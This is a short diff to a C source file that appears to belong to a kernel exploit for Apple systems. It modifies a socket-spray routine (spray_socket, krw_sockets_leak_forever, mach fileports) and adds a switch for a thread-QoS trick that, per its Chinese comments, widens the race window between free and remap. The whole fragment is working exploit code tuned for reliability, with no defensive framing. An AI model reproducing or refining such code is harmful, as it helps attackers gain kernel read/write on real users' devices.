@@ -4,6 +4,10 @@
 #include <netinet/icmp6.h>
 #include <netinet/in.h>
 #include <pthread.h>
+#include <pthread/qos.h>
+
+// 一键开关：改成 0 即关闭 QoS trick，做单变量对照
+#define DS_ENABLE_QOS_TRICK 1
 #include <stdlib.h>
 #include <string.h>
 #include <sys/fileport.h>
@@ -47,19 +51,21 @@ void krw_sockets_leak_forever(void) {
 }
 
 uint64_t spray_socket(void) {
-    // NOTE:
-    // this will set so->so_background_thread to current thread
-    // allowing us to later retrieve our task/proc/...
-    // this is not part of the original exploit, but is useful to traverse to other objects
+#if DS_ENABLE_QOS_TRICK
+    // 把线程 QoS 打到 background，让内核给该 socket 的 so_background_thread 打标，
+    // 拉长 free 与 remap 之间的竞态窗口（wh1te4ever trick）。
     pthread_set_qos_class_self_np(QOS_CLASS_BACKGROUND, 0);
+#endif
     // create socket icmpv6
     int fd = socket(AF_INET6, SOCK_DGRAM, IPPROTO_ICMPV6);
     if (fd < 0) {
         LOG_ERR("socket create failed");
         return UINT64_MAX;
     }
+#if DS_ENABLE_QOS_TRICK
     // reset thread qos
     pthread_set_qos_class_self_np(QOS_CLASS_USER_INITIATED, 0);
+#endif
 
     // turn socket into mach fileport
     mach_port_t output_socket_port = MACH_PORT_NULL;
